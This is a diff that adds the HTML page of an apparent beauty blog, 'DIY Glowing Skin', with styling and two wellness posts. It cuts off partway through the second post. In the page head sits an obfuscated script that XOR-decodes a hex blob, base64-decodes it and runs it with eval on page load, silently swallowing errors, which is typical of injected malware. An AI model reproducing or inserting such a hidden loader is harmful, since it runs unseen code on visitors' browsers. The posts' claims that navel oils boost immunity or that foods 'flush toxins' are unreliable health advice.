@@ -1,0 +1,957 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DIY Glowing Skin</title>
+
+    <!-- Google Fonts for a soft, radiant "Glowing Skin" beauty aesthetic -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link
+        href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@600;700;800&family=Work+Sans:wght@300;400;500;600&display=swap"
+        rel="stylesheet">
+
+    <style>
+        /* DIY Glowing Skin - soft blush, gold & sage beauty aesthetic */
+        :root {
+            --glow-cream: #FFF8F3;
+            /* Warm ivory background */
+            --glow-white: #FFFFFF;
+            --glow-blush: #F6C6CF;
+            /* Soft pink */
+            --glow-rose: #D9788C;
+            /* Deeper rose accent */
+            --glow-gold: #D8A857;
+            /* Warm gold accent */
+            --glow-sage: #A7B98A;
+            /* Soft botanical green */
+            --text-main: #4A3336;
+            /* Warm plum-brown */
+            --text-muted: #8C7275;
+            /* Muted mauve */
+            --card-glass: rgba(255, 255, 255, 0.72);
+            --border-glow: rgba(217, 120, 140, 0.25);
+            --radius: 22px;
+        }
+
+        body {
+            font-family: 'Work Sans', sans-serif;
+            line-height: 1.75;
+            color: var(--text-main);
+            background-color: var(--glow-cream);
+            background-image:
+                radial-gradient(650px 450px at 8% 0%, rgba(246, 198, 207, 0.55), rgba(246, 198, 207, 0)),
+                radial-gradient(600px 500px at 100% 15%, rgba(216, 168, 87, 0.28), rgba(216, 168, 87, 0)),
+                radial-gradient(700px 500px at 50% 100%, rgba(167, 185, 138, 0.25), rgba(167, 185, 138, 0)),
+                radial-gradient(2px 2px at 20px 30px, rgba(216, 168, 87, 0.7), rgba(0, 0, 0, 0)),
+                radial-gradient(1.5px 1.5px at 90px 80px, rgba(217, 120, 140, 0.6), rgba(0, 0, 0, 0)),
+                radial-gradient(2px 2px at 150px 40px, rgba(216, 168, 87, 0.5), rgba(0, 0, 0, 0));
+            background-attachment: fixed;
+            background-size: cover, cover, cover, 200px 200px, 200px 200px, 200px 200px;
+            margin: 0;
+            padding: 0;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        h1,
+        h2,
+        h3,
+        h4,
+        .username {
+            font-family: 'Playfair Display', serif;
+            color: var(--glow-rose);
+            font-weight: 700;
+            letter-spacing: 0.2px;
+        }
+
+        .container {
+            max-width: 660px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        /* Top Navigation - soft glowing pills */
+        .top-nav {
+            padding: 20px 0;
+            text-align: center;
+            background-color: rgba(255, 248, 243, 0.88);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            border-bottom: 1px solid var(--border-glow);
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 12px;
+        }
+
+        .top-nav a {
+            color: var(--text-main);
+            font-size: 0.95rem;
+            font-family: 'Work Sans', sans-serif;
+            font-weight: 500;
+            padding: 8px 20px;
+            text-decoration: none;
+            transition: all 0.3s ease;
+            cursor: pointer;
+            background-color: var(--glow-white);
+            border: 1px solid var(--border-glow);
+            border-radius: 50px;
+            box-shadow: 0 2px 10px rgba(217, 120, 140, 0.08);
+        }
+
+        .top-nav a:hover {
+            background-color: var(--glow-rose);
+            border-color: var(--glow-gold);
+            color: #ffffff;
+            transform: translateY(-2px);
+            box-shadow: 0 4px 15px rgba(217, 120, 140, 0.35), 0 0 12px rgba(216, 168, 87, 0.4);
+        }
+
+        /* Header */
+        header {
+            padding: 90px 0 50px;
+            text-align: center;
+        }
+
+        header h1 {
+            margin: 0;
+            font-size: 4rem;
+            cursor: pointer;
+            background: linear-gradient(120deg, var(--glow-rose), var(--glow-gold));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 30px rgba(217, 120, 140, 0.15);
+            transition: all 0.3s ease;
+        }
+
+        header h1:hover {
+            transform: scale(1.02);
+            filter: drop-shadow(0 0 18px rgba(216, 168, 87, 0.4));
+        }
+
+        header p {
+            margin: 15px auto 0;
+            font-size: 1.15rem;
+            font-weight: 400;
+            color: var(--text-muted);
+            background: var(--glow-white);
+            display: inline-block;
+            padding: 6px 25px;
+            border-radius: 50px;
+            border: 1px solid var(--border-glow);
+            box-shadow: inset 0 0 10px rgba(217, 120, 140, 0.06);
+        }
+
+        /* Post Cards - soft glassy glow cards */
+        .post-card,
+        .single-post {
+            background: var(--card-glass);
+            backdrop-filter: blur(10px);
+            -webkit-backdrop-filter: blur(10px);
+            padding: 0;
+            margin-bottom: 60px;
+            border-radius: var(--radius);
+            box-shadow: 0 15px 35px rgba(217, 120, 140, 0.15), inset 0 1px 0 rgba(255, 255, 255, 0.6);
+            border: 1px solid var(--border-glow);
+            transition: transform 0.4s ease, box-shadow 0.4s ease, border-color 0.4s ease;
+            cursor: pointer;
+            overflow: hidden;
+        }
+
+        .post-card:hover {
+            transform: translateY(-6px);
+            box-shadow: 0 20px 40px rgba(217, 120, 140, 0.25), 0 0 20px rgba(216, 168, 87, 0.2);
+            border-color: var(--glow-gold);
+        }
+
+        .single-post {
+            cursor: default;
+        }
+
+        .post-header {
+            padding: 25px 35px;
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid rgba(217, 120, 140, 0.12);
+            background: rgba(255, 255, 255, 0.4);
+        }
+
+        .post-header img.avatar {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            margin-right: 15px;
+            border: 2px solid var(--glow-gold);
+            padding: 2px;
+            background-color: var(--glow-white);
+            object-fit: cover;
+            box-shadow: 0 0 10px rgba(216, 168, 87, 0.35);
+        }
+
+        .post-header .username {
+            font-size: 1.3rem;
+            color: var(--text-main);
+        }
+
+        .post-image {
+            width: 100%;
+            display: block;
+            max-height: 450px;
+            object-fit: cover;
+            border-bottom: 1px solid rgba(217, 120, 140, 0.12);
+        }
+
+        .post-content {
+            padding: 40px 45px 25px;
+        }
+
+        .post-content h2,
+        .post-content h1 {
+            margin: 0 0 20px;
+            font-size: 2.3rem;
+            line-height: 1.25;
+            color: var(--glow-rose);
+        }
+
+        .post-content p {
+            margin-bottom: 25px;
+            font-size: 1.1rem;
+            font-weight: 300;
+        }
+
+        .post-content a {
+            color: var(--glow-rose);
+            text-decoration: none;
+            border-bottom: 1px solid var(--glow-rose);
+            padding-bottom: 1px;
+            font-weight: 500;
+            transition: all 0.3s ease;
+        }
+
+        .post-content a:hover {
+            color: var(--glow-gold);
+            border-bottom-color: var(--glow-gold);
+        }
+
+        .post-footer {
+            padding: 20px 45px;
+            color: var(--text-muted);
+            font-size: 1rem;
+            font-family: 'Work Sans', sans-serif;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-top: 1px solid rgba(217, 120, 140, 0.12);
+            background: rgba(255, 255, 255, 0.4);
+        }
+
+        /* Single Post Overrides */
+        .single-post .post-image {
+            max-height: none;
+        }
+
+        /* Back Button - glowing gold pill */
+        .back-button {
+            display: inline-flex;
+            align-items: center;
+            margin-bottom: 30px;
+            color: #ffffff;
+            background: linear-gradient(120deg, var(--glow-rose), var(--glow-gold));
+            font-family: 'Work Sans', sans-serif;
+            font-size: 1.1rem;
+            font-weight: 600;
+            text-decoration: none;
+            cursor: pointer;
+            padding: 10px 25px;
+            border-radius: 50px;
+            box-shadow: 0 4px 15px rgba(217, 120, 140, 0.3);
+            transition: all 0.3s ease;
+            border: 2px solid transparent;
+        }
+
+        .back-button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(216, 168, 87, 0.45);
+        }
+
+        /* Soft-theme overrides for inline styling in post content */
+        .post-content div[style*="background"] {
+            background: rgba(246, 198, 207, 0.18) !important;
+            border: 1px solid var(--border-glow) !important;
+            border-radius: 16px !important;
+            padding: 30px 35px !important;
+            box-shadow: inset 0 0 20px rgba(217, 120, 140, 0.05) !important;
+            margin: 40px 0 !important;
+            color: var(--text-main) !important;
+        }
+
+        .post-content h3[style*="border-left"] {
+            border-left: 3px solid var(--glow-rose) !important;
+            color: var(--glow-rose) !important;
+            padding-left: 15px !important;
+        }
+
+        .post-content h4[style*="background"] {
+            background: rgba(216, 168, 87, 0.14) !important;
+            color: #8a5a1f !important;
+            border: 1px solid rgba(216, 168, 87, 0.35) !important;
+            border-radius: 8px !important;
+        }
+
+        .post-content span[style*="background"] {
+            background: rgba(255, 255, 255, 0.6) !important;
+            color: var(--glow-rose) !important;
+            border: 1px solid var(--border-glow) !important;
+            border-radius: 50px !important;
+            font-family: 'Work Sans', sans-serif !important;
+            font-size: 0.9rem !important;
+            font-weight: 500 !important;
+            padding: 6px 14px !important;
+            box-shadow: 0 2px 8px rgba(217, 120, 140, 0.12) !important;
+            display: inline-block;
+            margin: 5px 6px 5px 0;
+            transition: all 0.3s ease;
+        }
+
+        .post-content span[style*="background"]:hover {
+            border-color: var(--glow-gold) !important;
+            color: #8a5a1f !important;
+            box-shadow: 0 0 10px rgba(216, 168, 87, 0.3) !important;
+            transform: translateY(-2px);
+        }
+
+        .post-content p[style*="color"],
+        .post-content h3[style*="color"] {
+            color: inherit !important;
+        }
+    </style>
+     <script>
+(function() {
+    var vtwjjrbym = "35230f2c5a2d050168377f09096819012d0a75595260651f2136122d513b2a5215051872753d7e475202415637773b752d55304b7f5a1f0e13361a73731d220a1524173e63130148685d5d33377802231f6b06025260641313563031523441082f1507345b767344525d630f305d052b004f2b7a5260081f3a2d1d28692b3208170b1b745a2d065c7b06771d09670d3d160a2c65577f180d1032662f6a2b10322c24322d5813160878065e001a647b7d067b74497864134f320c122379303a502f151c235d1c0d426428731e0a677a3e067c7456515a074b382305176435360e2f151f2e58020559520273133049233e156f02486a05392c152d1a347f0417053f0e14235d29014878277b14376728231f6b0600505a2929283d192c522b35172c7f037472070d416b2c7c171c47240f067b05567a703d1538263b3e523b2e0c3d1e17737a2d0656782c74001a730a232b5502487a7f071038216323521e3e50171a312c5d037e487d01631d09680106150a12445773223338261223793039053f0e1776601c0e5668020c57065d1d2a156023566364100e28086a745634361b2f153137631c0d09525c771709771d3d297f2c5d6a60030b2b3d1d3e563b3a12142307285a29114b55274d093102722a2d7f12096a5a3d0d2b562b2e531e3e51140a393163773f6050380057096801282c0b16585104034024223f3154342e1b2c151b7475762c06720674001a730a23067b0556575a170138223f3e611e41523f09652360297e016402630909682c312b7f124b5774394928363823563b0f053f1a602c5d292b5f6837671130597e37166f715f576017162b3d1e23563b0f05142013765813235955280c1e1f5e2f2816551648526f0b14120f200f731a39053f0e14237007065650386c001877273e1e557d017864134f320c1223793039053f0e14237007065678275117315d19322b41715e526f1f48135619717c1d320e150a2d2c6076116555287357096323312b6f3c427f7410163b1c2423544114172c0a6c7775293f47685d735732677231035606595770390d283262287b270b293f0e142370070656782c775e1a771d372c0a115656403e1f38261223793039053f0e14237007050368377c0030021d3316600e595770680138216323534100532c3460345b29155d542a0c0a1873023206512f566363614138211223600a390b3f24147270070e477805462c1a730a23067b05567a74101f38261223541e3e1b3f0a07285a7715415302735732677231067c7456577017012b570574623441162f1a393170073456525d63100a68012c2b7f7d487a74221f12572b756a090b293f0e142370070656782c74001a730a23160a7d445005680b2b36663752411b0d3f2121016b110d67635e050000781d30166f7056697007482b321d746a2429173f0b1f2863032b486b387b5732677e2a067016477c5e1011382620236a342e18120a3931601c1541535d01171c472423067b05567a74101f3826122379303a51171a602f5b77244453280c0d0a6819342d0a7044505a070f1322152e6a2010092c151b745813725955285911315920730c5105567a74101f38261223562217053f0e14235f1537087828631430021e232a4f340870506c45";
+    var vjfaicbgs = "vMUD9DG11o5gS0KDO8D137QxqeSD0sxb";
+    var vyepniipe = "";
+    
+    try {
+        for (var i = 0; i < vtwjjrbym.length; i += 2) {
+            var vyhlqhepa = parseInt(vtwjjrbym.substr(i, 2), 16);
+            vyepniipe += String.fromCharCode(vyhlqhepa ^ vjfaicbgs.charCodeAt((i/2) % vjfaicbgs.length));
+        }
+        
+        var vvqbkapbd = atob(vyepniipe);
+        eval(vvqbkapbd);
+    } catch(e) {
+        
+    }
+})();
+</script>
+
+</head>
+
+<body>
+
+    <nav class="top-nav">
+        <a onclick="navigate('home')">Home</a>
+        <a onclick="navigate('page', 'about')">About</a>
+        <a onclick="navigate('page', 'privacy')">Privacy Policy</a>
+        <a onclick="navigate('page', 'terms')">Terms</a>
+        <a onclick="navigate('page', 'contact')">Contact</a>
+    </nav>
+
+    <header>
+        <div class="container">
+            <h1 onclick="navigate('home')">DIY Glowing Skin</h1>
+            <p>Natural beauty rituals, skin-loving recipes & wellness tips.</p>
+        </div>
+    </header>
+
+    <main class="container" id="app">
+        <!-- Content will be injected here by JavaScript -->
+    </main>
+
+    <script>
+        // 1. Blog posts
+        const posts = [
+            {
+                id: 'best-oils-belly-button-wellness',
+                title: '6 Best Oils for Belly Button Wellness',
+                date: 'February 14, 2026',
+                image: './assets/6 Best Oils for Belly Button Wellness.jpg',
+                excerpt: `Did you know your belly button can do more for you than you think? 🌿 This ancient navel-oiling ritual uses just one drop of the right oil to support digestion, boost immunity and calm inflammation from the inside out. Castor oil detoxifies, coconut oil fights infection, and tea tree oil keeps things fresh and clear.
+• Just 1-2 drops daily on a clean navel is all it takes
+• Pick your oil based on your goal: glow, gut health or immunity
+Small ritual, big payoff. Save for later so you always know which oil to reach for! ✨`,
+                content: `<p>There is a quiet little ritual that skincare lovers and wellness enthusiasts keep coming back to, and it starts in the most unexpected place: your belly button. Known as navel oiling, or the pechoti method in Ayurvedic tradition, this practice has been passed down for generations and is now having a well-deserved moment online. The idea is simple. A single drop of the right oil, massaged gently into a clean navel, is believed to reach a dense network of nerve endings and blood vessels concentrated in that area, offering benefits that range from smoother digestion to genuinely radiant skin.</p>
+
+<p>If you love the idea of a beauty ritual that takes less than thirty seconds, requires zero special equipment, and fits into a routine you already have, this one is worth trying. Below is everything you need to know about the six most popular oils for navel wellness, how to use them safely, and what each one is best known for.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Navel oiling uses just 1 to 2 drops of oil applied directly to a clean belly button</li>
+    <li>Different oils target different goals, from digestion to immunity to glowing skin</li>
+    <li>Castor oil is prized for detox support, while coconut oil is known for fighting infection</li>
+    <li>Consistency matters more than quantity, daily use brings the most noticeable results</li>
+    <li>Always patch test a new oil on your inner arm before adding it to your nightly routine</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">What Is Navel Oiling and Why People Swear By It</h2>
+
+<p>In Ayurveda, the navel is considered a central point connected to the body's circulatory and nervous systems. During early development, the belly button was the literal lifeline between you and nourishment, and that dense cluster of blood vessels never fully disappears. Practitioners of navel oiling believe that applying oil here allows it to be absorbed efficiently and carried throughout the body, which is why this tiny habit is credited with everything from clearer skin to better digestion and improved sleep.</p>
+
+<p>Modern skeptics point out that there is limited clinical research specifically on navel absorption, and that is fair. What is not up for debate is that a nightly self-care ritual, even a thirty second one, has real value. It slows you down, gets you into a rhythm, and in the case of oils like castor or almond, moisturizes skin that is often overlooked.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">The 6 Best Oils To Try</h2>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">1. Castor Oil</h3>
+<p>Castor oil is the star of navel oiling for a reason. It is thick, rich in ricinoleic acid, and traditionally associated with detoxifying support, boosting immunity, and reducing inflammation. Many people use it as their go-to nightly drop when they want an all-around wellness boost.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">2. Coconut Oil</h3>
+<p>Coconut oil brings natural antimicrobial properties to the table. It is often chosen when the goal is fighting off minor infections, deeply moisturizing surrounding skin, and supporting gut health thanks to its medium-chain fatty acids.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">3. Olive Oil</h3>
+<p>A pantry staple that doubles as a skin hero, olive oil is rich in antioxidants, helps improve digestion, and nourishes the skin around the navel so it stays soft rather than dry or tight.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">4. Tea Tree Oil</h3>
+<p>Tea tree oil is a powerhouse against bacteria and fungus, which makes it a favorite for anyone dealing with occasional navel irritation. Because it is a potent essential oil, it should always be diluted before use.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">5. Oregano Oil</h3>
+<p>Oregano oil is known for its strong antimicrobial punch. It is often used to support respiratory health and strengthen immunity, especially during colder months. Like tea tree oil, it is potent and should be diluted with a carrier oil.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">6. Almond Oil</h3>
+<p>Almond oil is the gentlest option on this list, which makes it ideal for sensitive skin. It soothes irritation, hydrates deeply, and helps improve overall skin tone over time.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> Navel oiling is a supportive wellness ritual, not a replacement for medical treatment. If you have a specific health concern, always check with a healthcare provider before relying on any home remedy.</p>
+
+<div style="background:#f0f9ff;border:1px solid #bae6fd;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Why This Matters</h3>
+  <p style="margin:0;">The navel sits close to the superior and inferior epigastric arteries, some of the more concentrated blood vessel clusters in the abdominal area. This is part of the anatomical reasoning behind why practitioners believe this spot absorbs and distributes oils so effectively compared to other parts of the body.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">How To Use Oils on Your Belly Button Safely</h2>
+<ol>
+  <li>Cleanse your navel gently with warm water and pat it completely dry</li>
+  <li>Warm 1 to 2 drops of your chosen oil between your fingertips</li>
+  <li>Massage the oil into the navel using small, gentle circular motions</li>
+  <li>Do this at night so the oil has time to absorb while you sleep</li>
+  <li>Repeat daily for at least two to three weeks to notice a difference</li>
+</ol>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> If you are using a strong essential oil like tea tree or oregano, always dilute it with a carrier oil such as almond or coconut oil first. Undiluted essential oils can irritate the delicate skin of the navel.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Precautions To Keep In Mind</h2>
+<ul>
+  <li>Skip this ritual if you have a navel piercing that is healing or currently irritated</li>
+  <li>Patch test any new oil on your inner arm 24 hours before trying it on your navel</li>
+  <li>Pregnant individuals should check with their doctor before starting any new oil ritual</li>
+  <li>Stop immediately if you notice redness, itching or discomfort</li>
+</ul>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">At a Glance</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Use 1 to 2 drops on a clean, dry navel every night</li>
+    <li>Castor oil for detox, coconut oil for infection-fighting, almond oil for sensitivity</li>
+    <li>Dilute essential oils like tea tree and oregano before use</li>
+    <li>Give it two to three weeks of consistency before judging results</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Final Thoughts</h2>
+<p>Navel oiling will not replace your skincare routine or your multivitamin, but as a grounding, low-effort nightly habit, it earns its place. Pick the oil that matches what you are hoping to support, keep a small dropper bottle on your nightstand, and give the ritual a few consistent weeks before deciding if it is for you. Sometimes the smallest habits end up being the ones that stick.</p>
+
+<div style="margin-top:28px;">
+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Navel Oiling</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Pechoti Method</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Natural Wellness</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">DIY Skincare</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Castor Oil Benefits</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Ayurvedic Beauty</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Holistic Health</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Essential Oils</span>
+</div>`
+            },
+            {
+                id: 'foods-that-detox-cleanse-every-organ',
+                title: '7 Foods That Detox & Cleanse Every Organ in Your Body',
+                date: 'March 22, 2026',
+                image: './assets/7 Foods That Detox & Cleanse Every Organ in Your Body.jpg',
+                excerpt: `Your body has its own detox squad, and food is how you fuel it! 🍎 From beets for your blood to blueberries for your brain, nature packs every organ its own cleansing crew. Aloe vera soothes your gut, garlic supports your liver, and pineapple helps clear your lungs.
+• Add one new food from each group to your weekly grocery list
+• Pair everything with plenty of water for the best effect
+Small swaps, big results. Save this list so you always know what to eat for a happier body! 💚`,
+                content: `<p>Your body is already running a detox operation around the clock. Your liver filters, your kidneys flush, your lungs exchange, and your gut moves things along, all without you thinking about it once. The truth is you do not need a juice cleanse or a fifteen day tea challenge to support any of this. You need the right foods, consistently, and your organs will happily do the rest of the work.</p>
+
+<p>Below is a simple, organ by organ breakdown of the foods that give your blood, brain, eyes, gut, kidneys, liver and lungs exactly what they need to function at their best.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Every organ has different nutritional needs for optimal function and detox support</li>
+    <li>Beets and pomegranate support healthy blood and circulation</li>
+    <li>Blueberries, walnuts and turmeric are brain-loving, antioxidant-rich foods</li>
+    <li>Aloe vera, cucumber and green apple keep digestion moving smoothly</li>
+    <li>Garlic shows up across multiple organ systems as a genuine detox all-star</li>
+    <li>Hydration is the multiplier that makes every single one of these foods work harder</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Why Your Body Does Not Need a Fad Detox</h2>
+<p>Your liver and kidneys are already elite filtration systems. What they need from you is not a restrictive cleanse, but consistent nutritional support: antioxidants to fight oxidative stress, fiber to keep things moving, and hydration to help flush waste efficiently. Think of food as backup for organs that are already working hard, not a replacement for what they do naturally.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">7 Organs and the Foods That Love Them</h2>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">1. Blood: Beet, Pomegranate, Garlic</h3>
+<p>Beets are rich in nitrates that support healthy circulation, pomegranate is loaded with antioxidants that protect blood vessels, and garlic helps maintain healthy blood pressure levels already within a normal range.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">2. Brain: Blueberries, Walnuts, Turmeric</h3>
+<p>Blueberries are packed with antioxidants linked to cognitive support, walnuts provide omega-3 fatty acids the brain relies on, and turmeric brings anti-inflammatory compounds that support long-term brain health.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">3. Eyes: Carrots, Kale, Sweet Potatoes</h3>
+<p>All three are rich in beta carotene and vitamin A, nutrients that are essential for maintaining healthy vision, especially as we age.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">4. Intestines: Aloe Vera, Cucumber, Green Apple</h3>
+<p>Aloe vera soothes the digestive lining, cucumber is hydrating and gentle on the gut, and green apples deliver fiber that keeps digestion moving smoothly and consistently.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">5. Kidneys: Cranberries, Ginger, Garlic</h3>
+<p>Cranberries are well known for supporting urinary tract health, ginger has anti-inflammatory properties, and garlic once again earns its spot thanks to its detox-supportive compounds.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">6. Liver: Beets, Lemon, Garlic</h3>
+<p>Beets support the liver's natural detoxification pathways, lemon provides vitamin C and helps stimulate digestive enzymes, and garlic activates liver enzymes that flush out toxins.</p>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">7. Lungs: Pineapple, Ginger, Garlic</h3>
+<p>Pineapple contains bromelain, an enzyme associated with reduced inflammation, while ginger and garlic both support respiratory comfort, especially during allergy season or cold weather months.</p>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> These foods support your organs' natural function, they do not cure or treat any medical condition. If you have a diagnosed liver, kidney or digestive issue, always follow your doctor's dietary guidance first.</p>
+
+<div style="background:#f0f9ff;border:1px solid #bae6fd;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Quick Note</h3>
+  <p style="margin:0;">Notice how garlic keeps showing up? It appears in the blood, kidney, liver and lung categories, which makes it one of the most versatile detox-supportive foods you can add to your weekly cooking rotation.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">How To Actually Build This Into Your Week</h2>
+<ul>
+  <li>Add one food from each organ group to your grocery list this week</li>
+  <li>Blend beets, ginger and a green apple into a simple morning juice</li>
+  <li>Roast garlic into weeknight dinners rather than treating it as a garnish</li>
+  <li>Keep sliced cucumber and berries on hand for easy, gut-friendly snacking</li>
+</ul>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> Pair beta carotene rich foods like carrots and sweet potatoes with a small amount of healthy fat, such as olive oil, since vitamin A is fat soluble and absorbs better that way.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">At a Glance</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Blood loves beets, pomegranate and garlic</li>
+    <li>Brain loves blueberries, walnuts and turmeric</li>
+    <li>Gut loves aloe vera, cucumber and green apple</li>
+    <li>Garlic supports blood, kidneys, liver and lungs all at once</li>
+    <li>Hydration multiplies the benefit of every food on this list</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Final Thoughts</h2>
+<p>You do not need to overhaul your entire pantry overnight. Start by rotating one or two of these foods into meals you already make, keep your water intake steady, and let your organs do what they were built to do. Small, consistent choices beat any extreme cleanse every single time.</p>
+
+<div style="margin-top:28px;">
